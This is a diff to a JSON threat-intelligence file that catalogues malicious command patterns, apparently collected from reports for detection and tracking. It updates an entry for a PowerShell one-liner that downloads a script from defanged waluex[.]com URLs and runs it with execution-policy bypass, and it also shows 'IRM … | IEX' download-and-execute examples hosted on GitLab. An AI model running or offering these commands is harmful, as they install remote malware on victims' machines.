@@ -688,6 +688,27 @@
     ]
   },
   {
+    "Pattern": "powershell -nop -c \"$fl=$env:TEMP+'\\mn.ps1'; powershell curl.exe -sk -o $fl '<URL>';powershell -ep bypass -File $fl\"",
+    "DistinctPayloadCount": 5,
+    "ReportCount": 5,
+    "FirstSeen": "2026-12-07T23:44:25.438000+00:00",
+    "LastSeen": "2026-12-13T23:02:00.700000+00:00",
+    "ReportIds": [
+      "cmxdx38dh02j30omld8hal65w",
+      "cmxdxo3om02ng0omlywjr7h1z",
+      "cmxe13uah03tz0omlyxjwjt6t",
+      "cmxgdazz702690omlcxiyqmaq",
+      "cmxmg7sun040s0omlry7stkty"
+    ],
+    "PayloadExamples": [
+      "powershell -nop -c \"$fl=$env:TEMP+'\\mn.ps1'; powershell curl.exe -sk -o $fl 'https://waluex[.]com/HOb3znr';powershell -ep bypass -File $fl\"",
+      "powershell -nop -c \"$fl=$env:TEMP+'\\mn.ps1'; powershell curl.exe -sk -o $fl 'https://waluex[.]com/PiX4YUQ';powershell -ep bypass -File $fl\"",
+      "powershell -nop -c \"$fl=$env:TEMP+'\\mn.ps1'; powershell curl.exe -sk -o $fl 'https://waluex[.]com/WNSBiH4';powershell -ep bypass -File $fl\"",
+      "powershell -nop -c \"$fl=$env:TEMP+'\\mn.ps1'; powershell curl.exe -sk -o $fl 'https://waluex[.]com/sQOeK89';powershell -ep bypass -File $fl\"",
+      "powershell -nop -c \"$fl=$env:TEMP+'\\mn.ps1'; powershell curl.exe -sk -o $fl 'https://waluex[.]com/zvjliP0';powershell -ep bypass -File $fl\""
+    ]
+  },
+  {
     "Pattern": "IRM <URL> | IEX",
     "DistinctPayloadCount": 4,
     "ReportCount": 37,
@@ -737,25 +758,6 @@
       "IRM gitlab[.]com/be1c-3b11c244d2b2/c51-4347-a849-277d05af17c/-/raw/main/42d3-a28c-7c2cd855807e | IEX",
       "IRM gitlab[.]com/dryion515/d837-7a1b-4e39-8944-9dd2ba91e1bd/-/raw/main/e4ac-5c3d-409c-8341-3b8d72961932 | IEX",
       "IRM gitlab[.]com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b | IEX"
-    ]
-  },
-  {
-    "Pattern": "powershell -nop -c \"$fl=$env:TEMP+'\\mn.ps1'; powershell curl.exe -sk -o $fl '<URL>';powershell -ep bypass -File $fl\"",
-    "DistinctPayloadCount": 4,
-    "ReportCount": 4,
-    "FirstSeen": "2026-12-07T23:44:25.438000+00:00",
-    "LastSeen": "2026-12-09T16:53:54.036000+00:00",
-    "ReportIds": [
-      "cmxdx38dh02j30omld8hal65w",
-      "cmxdxo3om02ng0omlywjr7h1z",
-      "cmxe13uah03tz0omlyxjwjt6t",
-      "cmxgdazz702690omlcxiyqmaq"
-    ],
-    "PayloadExamples": [
-      "powershell -nop -c \"$fl=$env:TEMP+'\\mn.ps1'; powershell curl.exe -sk -o $fl 'https://waluex[.]com/HOb3znr';powershell -ep bypass -File $fl\"",
-      "powershell -nop -c \"$fl=$env:TEMP+'\\mn.ps1'; powershell curl.exe -sk -o $fl 'https://waluex[.]com/PiX4YUQ';powershell -ep bypass -File $fl\"",
-      "powershell -nop -c \"$fl=$env:TEMP+'\\mn.ps1'; powershell curl.exe -sk -o $fl 'https://waluex[.]com/WNSBiH4';powershell -ep bypass -File $fl\"",
-      "powershell -nop -c \"$fl=$env:TEMP+'\\mn.ps1'; powershell curl.exe -sk -o $fl 'https://waluex[.]com/sQOeK89';powershell -ep bypass -File $fl\""
     ]
   },
   {
